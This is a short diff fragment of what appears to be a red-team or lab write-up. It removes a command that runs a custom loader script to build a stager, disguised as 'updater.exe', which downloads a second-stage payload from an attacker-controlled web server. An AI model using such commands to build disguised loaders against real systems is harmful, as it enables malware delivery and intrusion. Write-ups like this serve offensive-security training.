@@ -222,12 +222,5 @@ Serving HTTP on 0.0.0.0 port 80 (http://0.0.0.0:80/) ...
 Ill start the web server
 
 ```python
-❯❯❯ python3 gen_loader.py -u http://10.200.154.169/http.x64.bin -t exe -o updater.exe
-```
-
-Then ill use my custom loader script to generate a stager in the format of an exe, this will be the second stage
-
-```python
 
 ```
-
